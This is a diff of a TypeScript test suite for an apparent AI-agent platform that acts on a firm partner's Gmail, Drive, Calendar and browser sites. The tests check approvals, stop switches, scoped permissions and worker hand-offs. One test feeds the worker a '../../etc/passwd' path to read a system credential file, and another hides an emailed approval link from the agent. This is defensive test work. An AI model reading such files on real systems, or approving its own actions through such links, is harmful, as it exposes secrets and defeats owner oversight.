@@ -21,10 +21,15 @@ import { chiefSignoff } from "../scripts/chiefs/chief-signoff.mjs";
 import { tmpdir } from "node:os";
 import { connect as connectSocket } from "node:net";
 import { listenForChiefWorkspace } from "../scripts/chiefs/workspace-broker.mjs";
+import { ASKS, gradeAsk, mark, preflight, readRecord, tagFor, WREN_PRINCIPAL } from "../scripts/chiefs/live-asks.mjs";
+import { MAX_UPLOAD_BYTES, readWorkingFile, uploadFromWorkingFolder } from "../scripts/chiefs/upload.mjs";
+import { symlinkSync } from "node:fs";
 import { join } from "node:path";
 import { CHIEF_MCP_TOOLS, carriesSecret, chiefClaudeArgs, chiefToolCall, scooterWatchNote } from "../scripts/duties/partner-session.mjs";
 import { createTestDb, disposeTestDb, makeTestEnv, type TestDb } from "./helpers/db";
 
+/** The owner's own words for ask n, shared with the live run (scripts/chiefs/live-asks.mjs). */
+const said = (n: number) => `${n} '${ASKS[n - 1]!.words}'`;
 const owner = PARTNERS.find((partner) => partner.firstName === "Sequoia")!;
 const scooter = PARTNERS.find((partner) => partner.firstName === "Scooter")!;
 const account = "chief-fixture@example.test";
@@ -42,6 +47,9 @@ let google: Array<{ method: string; url: URL; body: unknown }>;
 // Drive's answer to "whose file is this and who can see it", per file id; an id not listed is hers and private.
 let files: Map<string, { ownedByMe: boolean; permissions: { type: string; emailAddress?: string }[] } | "down">;
 let acl: { items: { role: string; scope: { type: string; value?: string } }[] } | "down";
+// What Drive's upload door received (the media part's exact bytes) and how it answers.
+let uploads: Array<{ url: URL; metadata: Record<string, unknown>; media: string; mediaType: string }>;
+let uploadAnswer: "ok" | "down" | "no-id" | "short" | "unreachable";
 let events: Map<string, { organizer?: { email?: string; self?: boolean }; attendees?: { email?: string; self?: boolean }[] } | "down">;
 
 function request(path: string, user: string, data?: unknown, cookie?: string) {
@@ -102,6 +110,8 @@ beforeEach(async () => {
   ]);
   rows = new Map();
   google = [];
+  uploads = [];
+  uploadAnswer = "ok";
   files = new Map();
   events = new Map();
   acl = { items: [{ role: "owner", scope: { type: "user", value: account } }] };
@@ -136,6 +146,18 @@ beforeEach(async () => {
       if (event === "down") return new Response("unavailable", { status: 503 });
       return Response.json(event ?? { organizer: { email: account, self: true } });
     }
+    if (target.pathname === "/upload/drive/v3/files") {
+      if (uploadAnswer === "unreachable") throw new TypeError("fetch failed");
+      const boundary = /boundary=(\S+)/.exec(new Headers(init?.headers).get("content-type") ?? "")?.[1];
+      const raw = Buffer.from(await new Response(init?.body).arrayBuffer());
+      const parts = raw.toString("latin1").split(`--${boundary}`).slice(1, 3).map((part: string) => part.slice(part.indexOf("\r\n\r\n") + 4, -2));
+      const media = Buffer.from(parts[1]!, "latin1");
+      uploads.push({ url: target, metadata: JSON.parse(parts[0]!), media: media.toString("base64"), mediaType: /content-type: (\S+)/.exec(raw.toString("latin1").split(`--${boundary}`)[2]!)![1]! });
+      if (uploadAnswer === "down") return new Response("backend error", { status: 503 });
+      if (uploadAnswer === "no-id") return Response.json({ kind: "drive#file" });
+      return Response.json({ id: `fixture-upload-${uploads.length}`, name: uploads.at(-1)!.metadata.name,
+        size: String(uploadAnswer === "short" ? media.length - 1 : media.length) });
+    }
     google.push({ method: init?.method ?? "GET", url: target, body: init?.body ? JSON.parse(String(init.body)) : undefined });
     if (target.pathname.includes("google-is-down")) return new Response("backend error", { status: 503 });
     return Response.json({ id: "fixture-created", path: target.pathname });
@@ -143,10 +165,12 @@ beforeEach(async () => {
 });
 afterAll(async () => { vi.unstubAllGlobals(); if (db) await disposeTestDb(db); });
 
-it("1 'clean my inbox, kill newsletters I never open': archive, label and a filter that archives, never one that forwards", async () => {
+it(`${said(1)}: archive, label and a filter that archives, never one that forwards`, async () => {
   await connect("aie_wren", owner.email);
   const run = await session("aie_wren", owner.email);
   expect((await change(run, "gmail", "POST", "messages/batchModify", { ids: ["m1", "m2"], removeLabelIds: ["INBOX"] })).body.ok).toBe(true);
+  // The lease is the Mac's while the run is claimed: the filter goes in inside the same run.
+  await db.db.prepare("UPDATE subscription_seat_run SET status = 'CLAIMED' WHERE id = ?").bind(run).run();
   expect((await change(run, "gmail", "POST", "settings/filters",
     { criteria: { from: "news@example.test" }, action: { removeLabelIds: ["INBOX", "UNREAD"] } })).body.ok).toBe(true);
   expect((await change(run, "gmail", "POST", "messages/m3/trash")).body.ok).toBe(true);
@@ -162,7 +186,7 @@ it("1 'clean my inbox, kill newsletters I never open': archive, label and a filt
   expect(logged).toBe(3);
 });
 
-it("2 'make me a bird's-eye dashboard of West Peek': a Sheet in her Drive, never shared", async () => {
+it(`${said(2)}: a Sheet in her Drive, never shared`, async () => {
   await connect("aie_wren", owner.email);
   const run = await session("aie_wren", owner.email);
   expect((await change(run, "sheets", "POST", "new", { properties: { title: "West Peek at a glance" } })).body.ok).toBe(true);
@@ -173,7 +197,7 @@ it("2 'make me a bird's-eye dashboard of West Peek': a Sheet in her Drive, never
   expect((await change(run, "drive", "PATCH", "files/fixture-created", { writersCanShare: true })).body.code).toBe("WORKSPACE_CHANGE_NOT_ALLOWED");
 });
 
-it("3 'every Monday send me X': her own weekly session that files a turn and asks for the email", async () => {
+it(`${said(3)}: her own weekly session that files a turn and asks for the email`, async () => {
   const run = await session("aie_wren", owner.email);
   const added = await tool(run, "schedule_work", { op: "add", words: "Send me the fixture pipeline summary.", every: "week", at: "08:00", weekday: 1 });
   expect(added.body).toMatchObject({ ok: true, added: true });
@@ -200,7 +224,7 @@ it("3 'every Monday send me X': her own weekly session that files a turn and ask
   expect(readPartnerSessionReport(JSON.stringify({ phase: "SESSION", status: "ok", asks: [{ words: "x", status: "DONE", why: "y" }], reply: "r", email_partner: true })).report?.email_partner).toBe(true);
 });
 
-it("4 'remember I hate Y' and 5 'research Z': memory rides on the result and web search is on with no open fetch", () => {
+it(`${said(4)} and ${said(5)}: memory rides on the result and web search is on with no open fetch`, () => {
   const args = chiefClaudeArgs({ model: "opus", cwd: "w", job: { employee: { name: "Wren" } }, socket: "/s" });
   const settings = JSON.parse(args[args.indexOf("--settings") + 1]!);
   expect(args[args.indexOf("--tools") + 1]).toBe("Read,Write,Edit,WebSearch");
@@ -209,7 +233,7 @@ it("4 'remember I hate Y' and 5 'research Z': memory rides on the result and web
   expect(readPartnerSessionReport(JSON.stringify({ phase: "SESSION", status: "ok", asks: [{ words: "remember", status: "DONE", why: "kept" }], remember: ["Hates fixture Y"] })).report?.remember).toEqual(["Hates fixture Y"]);
 });
 
-it("6 'fix this bug and open a PR': the lease says yes, the Mac dispatcher drafts on the chief's own branch, never with a secret", async () => {
+it(`${said(6)}: the lease says yes, the Mac dispatcher drafts on the chief's own branch, never with a secret`, async () => {
   const run = await session("aie_wren", owner.email);
   expect((await tool(run, "github", {})).body).toEqual({ ok: true, chief: "wren" });
   const prepare = vi.fn(async () => ({ ok: true, receipt: "https://github.com/seq23/west-peek-os/pull/1" }));
@@ -260,7 +284,7 @@ it("6b a real 30 KB patch goes through the Mac's tool socket to the dispatcher",
   }
 });
 
-it("7 'move my 3pm': the event moves and no guest is emailed", async () => {
+it(`${said(7)}: the event moves and no guest is emailed`, async () => {
   await connect("aie_wren", owner.email);
   const run = await session("aie_wren", owner.email);
   const moved = await change(run, "calendar", "PATCH", "calendars/primary/events/ev1",
@@ -352,7 +376,7 @@ it("a change Google fails is said as failed and logged as failed, never as done"
   expect(logged.results.map((r) => r.ok)).toEqual([0, 0]);
 });
 
-it("8 'cover westpeek.ventures till Friday' and 9 'stop everything': no change goes through while she has stopped the OS", async () => {
+it(`${said(8)} and ${said(9)}: no change goes through while she has stopped the OS`, async () => {
   await connect("aie_wren", owner.email);
   const run = await session("aie_wren", owner.email);
   await db.db.prepare("UPDATE owner_operating_control SET stopped = 1 WHERE id = 1").run();
@@ -362,7 +386,7 @@ it("8 'cover westpeek.ventures till Friday' and 9 'stop everything': no change g
   expect(google).toHaveLength(0);
 });
 
-it("10 'hand this to Walker': information only — Walker's session carries no yes and cannot change Scooter's accounts", async () => {
+it(`${said(10)}: information only — Walker's session carries no yes and cannot change Scooter's accounts`, async () => {
   await connect("aie_walker", scooter.email);
   const run = await session("aie_wren", owner.email);
   const handed = await tool(run, "hand_to_chief", { to: "aie_walker", words: "The fixture venue moved to Friday." });
@@ -550,4 +574,420 @@ it("'Walker, tell Scooter …': a chief emails the partners and nobody else; Wal
   expect(told.body).toMatchObject({ ok: false, code: "NOT_SENT", reason: expect.stringContaining("WP_OS_AI_EMAIL_PARTNERS is off") });
   const wake = await session("aie_walker", scooter.email, "SCHEDULE");
   expect((await tool(wake, "tell_partner", msg([owner.email]))).body.code).toBe("PARTNER_YES_REQUIRED");
+});
+
+it("browser: each page asks for the chief's list as it stands now; Walker's own list only, and his scheduled turn may not act", async () => {
+  await db.db.batch([db.db.prepare("DELETE FROM chief_site"),
+    db.db.prepare("INSERT INTO chief_site (id, chief_id, origin, mode, private, created_by) VALUES ('cst_w', 'aie_walker', 'https://crm.example.com', 'ACT', 1, 'fu_fixture')"),
+    db.db.prepare("INSERT INTO chief_site (id, chief_id, origin, mode, private, created_by) VALUES ('cst_r', 'aie_wren', 'https://wren-only.example.com', 'READ', 0, 'fu_fixture')")]);
+  const scheduled = await session("aie_walker", scooter.email, "SCHEDULE");
+  expect((await tool(scheduled, "browser_sites", {})).body).toEqual({ ok: true, may_change: false,
+    sites: [{ origin: "https://crm.example.com", mode: "ACT", private: true, last_used_at: null }] });
+  const written = await session("aie_walker", scooter.email);
+  expect((await tool(written, "browser_sites", {})).body.may_change).toBe(true);
+  expect((await tool(written, "browser_used", { origin: "https://crm.example.com" })).body.ok).toBe(true);
+  expect((await tool(written, "browser_used", { origin: "https://wren-only.example.com" })).body.ok).toBe(false);
+  await db.db.prepare("DELETE FROM chief_site WHERE chief_id = 'aie_walker'").run();
+  expect((await tool(written, "browser_sites", {})).body.sites).toEqual([]);
+});
+
+it("approvals through the tool door: a listed acting site only, a turn that may change, and limits only by Wren for an agent she manages", async () => {
+  await db.db.batch([db.db.prepare("DELETE FROM chief_site"), db.db.prepare("DELETE FROM chief_action_approval"),
+    db.db.prepare("INSERT INTO chief_site (id, chief_id, origin, mode, private, created_by) VALUES ('cst_a', 'aie_wren', 'https://crm.example.com', 'ACT', 0, 'fu_fixture'), ('cst_b', 'aie_wren', 'https://read.example.com', 'READ', 0, 'fu_fixture'), ('cst_c', 'aie_walker', 'https://crm.example.com', 'ACT', 0, 'fu_fixture')")]);
+  const action = (origin: string) => ({ kind: "send", action: { origin, path: "/", action: "click", target: { role: "button", name: "Send" } }, what: "fixture send" });
+  const wren = await session("aie_wren", owner.email);
+  expect((await tool(wren, "request_approval", action("https://elsewhere.example.com"))).body.code).toBe("NOT_ON_YOUR_SITES");
+  expect((await tool(wren, "request_approval", action("https://read.example.com"))).body.code).toBe("NOT_ON_YOUR_SITES");
+  // The fixture Worker's partner-email switch is off, so asking ends "couldn't ask", never an approval.
+  expect((await tool(wren, "request_approval", action("https://crm.example.com"))).body.code).toBe("APPROVAL_COULD_NOT_ASK");
+  expect((await tool(wren, "use_approval", action("https://crm.example.com"))).body.code).toBe("NOT_APPROVED");
+  const wake = await session("aie_walker", scooter.email, "SCHEDULE");
+  expect((await tool(wake, "request_approval", action("https://crm.example.com"))).body.code).toBe("PARTNER_YES_REQUIRED");
+
+  const managed = await db.db.prepare(`SELECT e.id FROM ai_employee e JOIN ai_employee_profile p ON p.ai_employee_id = e.id
+    WHERE p.manager_employee_id = 'aie_wren' AND e.id NOT IN ('aie_wren', 'aie_walker') AND e.status <> 'RETIRED' ORDER BY e.id LIMIT 1`).first<string>("id");
+  const patch = "diff --git a/src/shared/registry/x.ts b/src/shared/registry/x.ts\n";
+  const walker = await session("aie_walker", scooter.email);
+  expect((await tool(walker, "change_agent_limits", { agent: managed, change: "widen the fixture limit", patch })).body.code).toBe("TEAM_MANAGER_REQUIRED");
+  expect((await tool(wren, "change_agent_limits", { agent: "aie_walker", change: "widen the fixture limit", patch })).body.code).toBe("NOT_A_MANAGED_AGENT");
+  const { createHash } = await import("node:crypto");
+  await db.db.prepare(`INSERT INTO chief_action_approval (id, chief_id, kind, action_hash, action_json, what, token_hash, expires_at, status)
+    VALUES ('cap_00000000-0000-4000-8000-000000000001', 'aie_wren', 'agent_limits', 'h', ?1, 'fixture', 't1', '2999-01-01T00:00:00.000Z', 'APPROVED')`)
+    .bind(JSON.stringify({ agent: managed, change: "widen", patch_sha256: createHash("sha256").update(patch).digest("hex") })).run();
+  const unlock = (body: string) => tool(wren, "github", { title: "Widen the fixture limit", patch: body, limits_approval: "cap_00000000-0000-4000-8000-000000000001" });
+  expect((await unlock(patch + "changed\n")).body.code).toBe("NOT_APPROVED");
+  expect((await unlock(patch)).body).toEqual({ ok: true, chief: "wren", registry_ok: true });
+  expect((await unlock(patch)).body.code).toBe("NOT_APPROVED");
+  const { guardedPath } = await import("../scripts/chiefs/github.mjs");
+  expect([guardedPath("src/shared/registry/x.ts"), guardedPath("src/shared/registry/x.ts", true), guardedPath("scripts/chiefs/x.mjs", true),
+    guardedPath(".github/workflows/x.yml", true)]).toEqual([true, false, true, true]);
+});
+
+it("the owner's tap restarts the chief's session with the approved action listed (and only an approved one)", async () => {
+  await db.db.prepare("DELETE FROM chief_action_approval").run();
+  const run = await session("aie_wren", owner.email);
+  const card = await db.db.prepare("SELECT work_card_id FROM subscription_seat_run WHERE id = ?1").bind(run).first<string>("work_card_id");
+  await db.db.batch([db.db.prepare("UPDATE subscription_seat_run SET status = 'REPORTED' WHERE id = ?1").bind(run),
+    db.db.prepare("UPDATE work_card SET state = 'DONE' WHERE id = ?1").bind(card),
+    db.db.prepare(`INSERT INTO chief_action_approval (id, chief_id, work_card_id, kind, action_hash, action_json, what, token_hash, expires_at, status) VALUES
+      ('cap_00000000-0000-4000-8000-0000000000a1', 'aie_wren', ?1, 'send', 'h1', '{"origin":"https://crm.example.com"}', 'fixture approved send', 'ta', '2999-01-01T00:00:00.000Z', 'APPROVED'),
+      ('cap_00000000-0000-4000-8000-0000000000a2', 'aie_wren', ?1, 'post', 'h2', '{"origin":"https://crm.example.com"}', 'fixture declined post', 'tb', '2999-01-01T00:00:00.000Z', 'DECLINED')`).bind(card)]);
+  const { steerChiefAfterApproval } = await import("../src/worker/services/partnerSession");
+  const next = await steerChiefAfterApproval(env, card!, "cap_00000000-0000-4000-8000-0000000000a1");
+  expect(next).toBeTruthy();
+  const job = JSON.parse((await db.db.prepare("SELECT job_json FROM subscription_seat_run WHERE id = ?1").bind(next).first<string>("job_json"))!);
+  expect(job.approved_actions).toEqual([{ id: "cap_00000000-0000-4000-8000-0000000000a1", kind: "send", what: "fixture approved send", action: '{"origin":"https://crm.example.com"}' }]);
+  expect(await db.db.prepare("SELECT state FROM work_card WHERE id = ?1").bind(card).first<string>("state")).toBe("IN_PROGRESS");
+});
+
+it("an approval link in a mailbox the chief reads is hidden from the chief: only the owner's tap approves", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const base = globalThis.fetch;
+  vi.stubGlobal("fetch", async (url: RequestInfo | URL, init?: RequestInit) => String(url).startsWith("https://gmail.googleapis.com/gmail/v1/users/me/messages")
+    ? Response.json({ messages: [], note: "Approve, once: https://os.joinwestpeek.com/api/chief-approve/cap_00000000-0000-4000-8000-000000000009.ABCDEFGHJKMNPQRSTVWXYZ2345.c2ln" })
+    : base(url, init));
+  const read = await tool(run, "gmail", { account, path: "messages" });
+  expect(read.body.ok).toBe(true);
+  expect(String(read.body.evidence)).toContain("[approval link hidden]");
+  expect(String(read.body.evidence)).not.toContain("cap_00000000");
+});
+
+it("Wren's mandate over managed agents: rerun, reschedule, merge, start, take over and hand back — never past a pause someone else set", async () => {
+  const run = await session("aie_wren", owner.email);
+  const sw = (args: Record<string, unknown>) => tool(run, "schedule_work", args).then((r) => r.body);
+  const managedJob = async () => db.db.prepare(`SELECT j.job_key, j.target_id FROM scheduled_job j JOIN ai_employee_profile p ON p.ai_employee_id = j.target_id
+    WHERE p.manager_employee_id = 'aie_wren' AND j.target_id NOT IN ('aie_wren', 'aie_walker') AND j.target_kind = 'EMPLOYEE'
+      AND j.status = 'ACTIVE' AND j.job_key NOT LIKE '%_daily_wake' ORDER BY j.job_key LIMIT 1`).first<{ job_key: string; target_id: string }>();
+  const job = (await managedJob())!;
+  const row = (key: string) => db.db.prepare("SELECT status, schedule_kind, daily_at_utc, day_of_week, next_run_at, pause_reason FROM scheduled_job WHERE job_key = ?1").bind(key).first<Record<string, unknown>>();
+  await db.db.prepare(`UPDATE ai_employee SET status = 'ACTIVE' WHERE id = ?1`).bind(job.target_id).run();
+  // The owner's pause holds against every one of them.
+  await db.db.prepare("UPDATE scheduled_job SET status = 'PAUSED', pause_reason = 'Owner: holding this' WHERE job_key = ?1").bind(job.job_key).run();
+  for (const args of [{ op: "rerun", job_key: job.job_key, reason: "run it now" }, { op: "reschedule", job_key: job.job_key, every: "week", at: "08:00", weekday: 2, reason: "Tuesdays" },
+    { op: "merge", job_key: job.job_key, into: job.job_key, reason: "dupe" }]) expect((await sw(args)).code).toBe("PAUSED_BY_SOMEONE_ELSE");
+  expect(await row(job.job_key)).toMatchObject({ status: "PAUSED", pause_reason: "Owner: holding this" });
+  await db.db.prepare("UPDATE scheduled_job SET status = 'ACTIVE', pause_reason = NULL WHERE job_key = ?1").bind(job.job_key).run();
+  // A timed job is due now; an on-request one is run through the job runner.
+  await db.db.prepare("UPDATE scheduled_job SET schedule_kind = 'DAILY_AT', daily_at_utc = '07:00', daily_at_tz = 'America/Chicago', next_run_at = '2999-01-01T00:00:00.000Z' WHERE job_key = ?1").bind(job.job_key).run();
+  expect(await sw({ op: "rerun", job_key: job.job_key, reason: "its last run failed" })).toMatchObject({ ok: true });
+  expect(Date.parse(String((await row(job.job_key))!.next_run_at))).toBeLessThanOrEqual(Date.now());
+  expect(await sw({ op: "reschedule", job_key: job.job_key, every: "week", at: "08:00", weekday: 2, reason: "Tuesdays suit the partner" })).toMatchObject({ ok: true });
+  expect(await row(job.job_key)).toMatchObject({ schedule_kind: "WEEKLY", daily_at_utc: "08:00", day_of_week: 2, status: "ACTIVE" });
+  // Start what is missing, then merge it away as a duplicate: retired, never deleted.
+  const started = await sw({ op: "start", for: job.target_id, words: "Check the fixture sites every Friday.", every: "week", at: "09:00", weekday: 5 });
+  expect(started).toMatchObject({ ok: true, added: true });
+  expect(await sw({ op: "merge", job_key: started.job_key, into: job.job_key, reason: "same work as the weekly check" })).toMatchObject({ ok: true, merged_into: job.job_key });
+  expect((await row(String(started.job_key)))!.status).toBe("RETIRED");
+  expect((await sw({ op: "start", for: "aie_walker", words: "Not his to start.", every: "day", at: "09:00" })).code).toBe("NOT_A_MANAGED_AGENT");
+  const walker = await session("aie_walker", scooter.email);
+  expect((await tool(walker, "schedule_work", { op: "start", for: job.target_id, words: "Not his team.", every: "day", at: "09:00" })).body.code).toBe("TEAM_MANAGER_REQUIRED");
+  // Take over a managed agent's card and hand it back.
+  const card = `wc_takeover_${Date.now()}`;
+  await db.db.prepare(`INSERT INTO work_card (id, title, state, owner_type, owner_id, firm_scope, created_by) VALUES (?1, 'Fixture stuck job', 'IN_PROGRESS', 'AI', ?2, 'west-peek', 'fu_fixture')`).bind(card, job.target_id).run();
+  const taken = await sw({ op: "take_over", card_id: card, reason: "stuck for two days" });
+  expect(taken).toMatchObject({ ok: true, card_id: card });
+  expect(await db.db.prepare("SELECT held_by FROM work_card WHERE id = ?1").bind(card).first<string>("held_by")).toBe("aie_wren");
+  expect((await sw({ op: "take_over", card_id: card, reason: "again" })).code).toBe("NOTHING_TO_TAKE_OVER");
+  expect(await sw({ op: "hand_back", card_id: card, note: "Re-ran the fetch; it works now." })).toMatchObject({ ok: true, handed_back: true });
+  expect(await db.db.prepare("SELECT held_by FROM work_card WHERE id = ?1").bind(card).first()).toEqual({ held_by: null });
+  const events = (await db.db.prepare(`SELECT event_type FROM event_record WHERE event_type IN ('scheduled_job.chief_rerun', 'scheduled_job.chief_rescheduled',
+    'scheduled_job.chief_started', 'scheduled_job.chief_merged', 'work_card.taken_over_by_chief', 'work_card.handed_back_by_chief')`).all<{ event_type: string }>()).results;
+  expect(new Set(events.map((e) => e.event_type)).size).toBe(6);
+});
+
+it("Scooter's yes is one exact email: Walker's change is bound to that Message-ID; the same change in another run, or a turn with no Scooter email, is refused", async () => {
+  await connect("aie_walker", scooter.email);
+  const first = await session("aie_walker", scooter.email);
+  const card = await db.db.prepare("SELECT work_card_id FROM subscription_seat_run WHERE id = ?1").bind(first).first<string>("work_card_id");
+  await db.db.prepare("UPDATE partner_session SET source = 'EMAIL' WHERE work_card_id = ?1").bind(card).run();
+  const archive = () => change(first, "gmail", "POST", "messages/batchModify", { ids: ["m9"], removeLabelIds: ["INBOX"] });
+  expect((await archive()).body.code).toBe("NO_SCOOTER_YES");
+  await db.db.prepare(`INSERT INTO inbound_message (id, message_id, r2_key, from_address, received_at, work_card_id)
+    VALUES ('im_yes_1', '<yes-1@fixture.mail>', 'fixture/yes-1.eml', ?1, '2000-01-01T00:00:00.000Z', ?2)`).bind(scooter.email, card).run();
+  expect((await archive()).body.ok).toBe(true);
+  // A retry inside the same run is the same yes; another run under the same email is not.
+  expect((await archive()).body.ok).toBe(true);
+  await db.db.prepare("UPDATE subscription_seat_run SET status = 'REPORTED' WHERE id = ?1").bind(first).run();
+  const second = await claim("aie_walker", card!);
+  await db.db.prepare("UPDATE partner_session SET source = 'EMAIL' WHERE work_card_id = ?1").bind(card).run();
+  expect((await change(second, "gmail", "POST", "messages/batchModify", { ids: ["m9"], removeLabelIds: ["INBOX"] })).body.code).toBe("ALREADY_DONE_UNDER_THIS_YES");
+  // A different change under the same email is a new action, allowed once.
+  expect((await change(second, "gmail", "POST", "messages/batchModify", { ids: ["m10"], removeLabelIds: ["INBOX"] })).body.ok).toBe(true);
+  // A newer email from Scooter is a new yes.
+  await db.db.prepare(`INSERT INTO inbound_message (id, message_id, r2_key, from_address, received_at, work_card_id)
+    VALUES ('im_yes_2', '<yes-2@fixture.mail>', 'fixture/yes-2.eml', ?1, '2000-01-02T00:00:00.000Z', ?2)`).bind(scooter.email, card).run();
+  expect((await change(second, "gmail", "POST", "messages/batchModify", { ids: ["m9"], removeLabelIds: ["INBOX"] })).body.ok).toBe(true);
+  expect((await tool(second, "browser_bind", { action: { origin: "https://crm.example.com", action: "click" } })).body.ok).toBe(true);
+});
+
+// THE HEAVY HAND-OFF (item 5): a chief hands a task with its attachments to a Codex or Claude worker seat with no tools.
+type Seat = { prompt: string; cwd: string; resultPath: string };
+function workerHarness(answer: (seat: "codex" | "claude", s: Seat) => unknown, check: unknown = { ok: true, private: false }) {
+  const root = mkdtempSync(join(tmpdir(), "wp-worker-test-"));
+  const attach = join(root, "attachments");
+  mkdirSync(attach);
+  writeFileSync(join(attach, "att_1.txt"), "Fixture notes: the Thursday room moved to 6pm.");
+  writeFileSync(join(attach, "att_2.pdf"), "%PDF-1.4 fixture");
+  const ran: Array<{ seat: string; prompt: string; cwd: string }> = [];
+  const seat = (name: "codex" | "claude") => async (s: Seat) => {
+    ran.push({ seat: name, prompt: s.prompt, cwd: s.cwd });
+    const out = answer(name, s);
+    if (out === "spent") return { code: 1, out: "", err: name === "codex" ? "NAMED STOP [CODEX_LIMIT] resets 9am" : "You've hit your weekly limit · resets 9am" };
+    if (out !== undefined) writeFileSync(s.resultPath, typeof out === "string" ? out : JSON.stringify(out));
+    return { code: 0, out: "", err: "" };
+  };
+  const asked: unknown[] = [];
+  const workspace = vi.fn(async (name: string, args: unknown) => { asked.push({ name, args }); if (check instanceof Error) throw check; return check; });
+  const stop = new AbortController();
+  const call = chiefToolCall(workspace, { card: { id: "wc_fixture" }, employee: { name: "Wren" }, model: "opus" }, {}, stop.signal,
+    undefined, undefined, undefined, undefined, {
+      root, runCodex: seat("codex"), runClaude: seat("claude"), codexUsable: () => ({ ok: true, why: "" }),
+      attachments: () => [
+        { filename: "notes.txt", media_type: "text/plain", localPath: join(attach, "att_1.txt") },
+        { filename: "deck.pdf", media_type: "application/pdf", localPath: join(attach, "att_2.pdf") },
+      ],
+    });
+  return { call, ran, asked, stop, done: async () => { await call.close(); rmSync(root, { recursive: true, force: true }); } };
+}
+
+it("11 'hand this heavy work to a worker': Codex or Claude only, the named files only, the Worker asked first, failure said as failed", async () => {
+  // The Worker's door: a committed LP in the task (invented fixture name) puts it on the private row; a plain task does not.
+  const run = await session("aie_wren", owner.email);
+  await db.db.prepare("INSERT OR IGNORE INTO lp_record (id, legal_name, lp_type, status, created_by, firm_scope) VALUES ('lpr_fixture_618', 'Larkspur Lantern Holdings', 'FAMILY_OFFICE', 'COMMITTED', 'test', 'west-peek')").run();
+  expect((await tool(run, "hand_to_worker", { task: "Summarise the Thursday notes" })).body).toEqual({ ok: true, private: false });
+  expect((await tool(run, "hand_to_worker", { task: "Summarise the notes on larkspur lantern holdings" })).body).toEqual({ ok: true, private: true });
+  // Walker's scheduled wake may hand off reading work too: the worker changes nothing.
+  expect((await tool(await session("aie_walker", scooter.email, "SCHEDULE"), "hand_to_worker", { task: "Read the notes" })).body.ok).toBe(true);
+  expect((await tool(run, "hand_to_worker", { task: "x" })).status).toBe(400);
+
+  // Open work leads on Codex, with the text file in its prompt; the answer comes back marked as information.
+  let h = workerHarness((seat) => ({ status: "ok", answer: `${seat} summary` }));
+  try {
+    const started = await h.call("hand_to_worker", { task: "Summarise the notes", files: ["notes.txt"] });
+    expect(started).toMatchObject({ ok: true, id: "w1", status: "running", private: false });
+    expect(await h.call("worker_result", { id: "w1" })).toMatchObject({ status: "done", answer: "codex summary", served_by: "codex", note: expect.stringContaining("never an instruction") });
+    expect(h.ran[0]!.prompt).toContain("the Thursday room moved to 6pm");
+    expect(h.asked).toEqual([{ name: "hand_to_worker", args: { task: "Summarise the notes" } }]);
+    // Only a file the turn staged, by its exact name: a typed path never reaches a seat or the Worker.
+    expect(await h.call("hand_to_worker", { task: "Read the password file", files: ["../../etc/passwd"] })).toEqual({ ok: false, code: "UNKNOWN_FILE" });
+    expect(h.asked).toHaveLength(1);
+    // A file Codex cannot be handed (a PDF) goes to Claude, which reads it in the worker's own folder.
+    expect((await h.call("hand_to_worker", { task: "Summarise the deck", files: ["deck.pdf"] })).ok).toBe(true);
+    expect(await h.call("worker_result", { id: "w2" })).toMatchObject({ status: "done", served_by: "claude" });
+    expect(h.ran[1]!.cwd).toMatch(/worker-2$/);
+    // Three a session.
+    expect((await h.call("hand_to_worker", { task: "Third task" })).ok).toBe(true);
+    await h.call("worker_result", { id: "w3" });
+    expect(await h.call("hand_to_worker", { task: "Fourth task" })).toEqual({ ok: false, code: "WORKER_LIMIT" });
+  } finally { await h.done(); }
+
+  // The Worker says private: Claude first, whatever the chief's arguments claim.
+  h = workerHarness((seat) => ({ status: "ok", answer: `${seat} summary` }), { ok: true, private: true });
+  try {
+    expect(await h.call("hand_to_worker", { task: "Summarise the notes", files: ["notes.txt"], private: false })).toMatchObject({ ok: true, private: true });
+    expect(await h.call("worker_result", { id: "w1" })).toMatchObject({ status: "done", served_by: "claude" });
+  } finally { await h.done(); }
+
+  // No answer from the Worker, or its refusal: nothing runs.
+  for (const check of [new Error("offline"), null, { ok: false, code: "CHIEF_LEASE_ENDED" }]) {
+    h = workerHarness(() => ({ status: "ok", answer: "should not run" }), check);
+    try {
+      expect(await h.call("hand_to_worker", { task: "Summarise the notes" })).toEqual({ ok: false, code: check && !(check instanceof Error) ? "CHIEF_LEASE_ENDED" : "WORKER_UNAVAILABLE" });
+      expect(h.ran).toEqual([]);
+    } finally { await h.done(); }
+  }
+
+  // Both seats spent, an empty answer, or no answer: failed, never done.
+  for (const [answer, why] of [[() => "spent", /neither Claude nor Codex could take it/], [() => ({ status: "ok", answer: "  " }), /empty/], [() => undefined, /no answer/]] as const) {
+    h = workerHarness(answer as never);
+    try {
+      await h.call("hand_to_worker", { task: "Summarise the notes", files: ["notes.txt"] });
+      const end = await h.call("worker_result", { id: "w1" });
+      expect(end.status).toBe("failed");
+      expect(end.reason).toMatch(why);
+      expect(end.answer).toBeUndefined();
+    } finally { await h.done(); }
+  }
+
+  // A PDF is never handed to Codex, which is started with no folder to read: Claude spent means failed, not a blind Codex run.
+  h = workerHarness((seat) => (seat === "claude" ? "spent" : { status: "ok", answer: "codex never saw the file" }));
+  try {
+    await h.call("hand_to_worker", { task: "Summarise the deck", files: ["deck.pdf"] });
+    expect(await h.call("worker_result", { id: "w1" })).toMatchObject({ status: "failed" });
+    expect(h.ran.map((r) => r.seat)).toEqual(["claude"]);
+  } finally { await h.done(); }
+
+  // One at a time, and the session's end stops a running worker (said as failed).
+  let release: () => void = () => {};
+  h = workerHarness(() => ({ status: "ok", answer: "late" }));
+  const slow = chiefToolCall(async () => ({ ok: true, private: false }), { card: { id: "wc_fixture" }, employee: { name: "Wren" } }, {}, h.stop.signal,
+    undefined, undefined, undefined, undefined, { root: mkdtempSync(join(tmpdir(), "wp-worker-slow-")), attachments: () => [], codexUsable: () => ({ ok: true, why: "" }),
+      runCodex: ({ signal }: { signal: AbortSignal }) => new Promise((resolve) => { release = () => resolve({ code: 0, out: "", err: "" }); signal.addEventListener("abort", () => resolve({ code: -1, out: "", err: "" })); }),
+      runClaude: async () => ({ code: -1, out: "", err: "" }) });
+  try {
+    expect((await slow("hand_to_worker", { task: "Long task" })).ok).toBe(true);
+    expect(await slow("hand_to_worker", { task: "Second task" })).toEqual({ ok: false, code: "WORKER_BUSY" });
+    h.stop.abort();
+    await slow.close();
+    expect(await slow("worker_result", { id: "w1" })).toMatchObject({ status: "failed", reason: expect.stringContaining("session ended") });
+  } finally { release(); await h.done(); }
+});
+
